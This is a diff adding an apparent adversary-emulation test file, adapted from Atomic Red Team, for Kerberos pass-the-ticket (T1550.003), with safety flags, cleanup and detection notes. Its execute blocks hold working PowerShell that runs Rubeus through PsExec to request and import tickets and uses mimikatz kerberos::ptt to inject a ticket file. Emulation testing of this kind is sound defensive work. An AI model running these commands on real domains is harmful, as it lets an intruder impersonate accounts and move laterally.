@@ -1,0 +1,131 @@
+attack_technique: T1550.003
+display_name: 'Use Alternate Authentication Material: Pass the Ticket'
+tactics:
+  - lateral-movement
+description: Adversaries import stolen Kerberos tickets into a logon session to authenticate as their owner without
+  the password.
+defenses:
+  - Credential Guard, Protected Users and short ticket lifetimes.
+  - Alerting on ticket anomalies (TGS without a TGT from the host).
+tests:
+  - id: 210ad2a1-454b-4687-8e8d-1efd13a8faa2
+    name: TGT requested on a host with Rubeus through PsExec, then a ticket passed locally
+    description: Uses PsExec to run Rubeus asktgt on a target host, copies the TGT back, then uses Rubeus asktgs /ptt
+      to get and import a service ticket for that host into the local session.
+    source:
+      type: art
+      art_guid: a2fc4ec5-12c6-4fb4-b661-961f23f359cb
+      art_name: Rubeus Kerberos Pass The Ticket
+      changes: Rubeus and PsExec come from the manifest; the password comes from SIMTEST_PTT_PASSWORD instead of an
+        input (ART's default is 'Password'); the ticket files stay in a private folder and are deleted; cleanup purges
+        the session's tickets as ART does; success checks Rubeus imported the ticket.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      target:
+        description: Host to get the TGT on.
+        type: string
+        default: localhost
+      user_name:
+        description: Account. Required.
+        type: string
+        default: ''
+      domain:
+        description: Domain.
+        type: string
+        default: $env:USERDOMAIN
+    dependencies:
+      - tool: rubeus-art
+      - tool: psexec
+      - check: if ((Get-CimInstance Win32_ComputerSystem).PartOfDomain) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The computer is joined to an Active Directory domain
+      - check: if ("#{user_name}" -and $env:SIMTEST_PTT_PASSWORD) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: user_name is set and SIMTEST_PTT_PASSWORD holds the password
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1550.003" | Out-Null
+        Set-Location "$env:TEMP\simtest-T1550.003"
+        & "#{tool:psexec}" -accepteula -nobanner \\#{target} -w c:\ -c "#{tool:rubeus-art}" asktgt /user:#{user_name} /password:$env:SIMTEST_PTT_PASSWORD /domain:#{domain} /outfile:simtest-ticket.kirbi
+        Move-Item -Force "\\#{target}\c$\simtest-ticket.kirbi" "$env:TEMP\simtest-T1550.003\ticket.kirbi"
+        $out = & "#{tool:rubeus-art}" asktgs /service:cifs/#{target} /ticket:"$env:TEMP\simtest-T1550.003\ticket.kirbi" /ptt | Out-String
+        $out
+        if ($out -notmatch "Ticket successfully imported") { exit 1 }
+        exit 0
+    success_criteria: Rubeus reports the service ticket imported.
+    cleanup:
+      shell: powershell
+      command: |
+        & "#{tool:rubeus-art}" purge 2>&1 | Out-Null
+        Set-Location $env:TEMP
+        Remove-Item "$env:TEMP\simtest-T1550.003", "\\#{target}\c$\simtest-ticket.kirbi" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\simtest-T1550.003") -or (Test-Path "\\#{target}\c$\simtest-ticket.kirbi"))
+        { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Kerberos tickets imported into logon sessions (mimikatz kerberos::ptt, Rubeus /ptt), TGS requests (4769)
+        without a matching TGT request from that host, and ticket files (.kirbi) on disk.
+      false_positives: None expected outside red team tooling.
+    references:
+      - https://attack.mitre.org/techniques/T1550/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1550.003/T1550.003.yaml
+
+  - id: e99613ec-23ad-477e-aad1-932f9c22e144
+    name: Kerberos ticket injected into the session with mimikatz kerberos::ptt
+    description: Imports a Kerberos ticket from a .kirbi file into the current logon session with mimikatz kerberos::ptt,
+      so the session uses it.
+    source:
+      type: art
+      art_guid: dbf38128-7ba7-4776-bedf-cc2eed432098
+      art_name: Mimikatz Kerberos Ticket Attack
+      changes: mimikatz comes from the hash-pinned manifest; ticket has no default (supply a lab .kirbi file); cleanup
+        purges the session's tickets (Windows gets fresh ones when needed); success checks mimikatz reported the import.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      ticket:
+        description: Ticket file (.kirbi) to import. Required.
+        type: path
+        default: ''
+    dependencies:
+      - tool: mimikatz
+      - check: if ("#{ticket}" -and (Test-Path "#{ticket}")) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The ticket file exists
+    execute:
+      shell: powershell
+      command: |
+        $out = & "#{tool:mimikatz}" "kerberos::ptt #{ticket}" "exit" 2>&1 | Out-String
+        $out
+        if ($out -notmatch ": OK") { exit 1 }
+        exit 0
+    success_criteria: mimikatz reports the ticket file imported OK.
+    cleanup:
+      shell: powershell
+      command: |
+        klist purge | Out-Null
+      verify: exit 0
+    analyst_notes:
+      triage: Kerberos tickets imported into logon sessions (mimikatz kerberos::ptt, Rubeus /ptt), TGS requests (4769)
+        without a matching TGT request from that host, and ticket files (.kirbi) on disk.
+      false_positives: None expected outside red team tooling.
+    references:
+      - https://attack.mitre.org/techniques/T1550/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1550.003/T1550.003.yaml
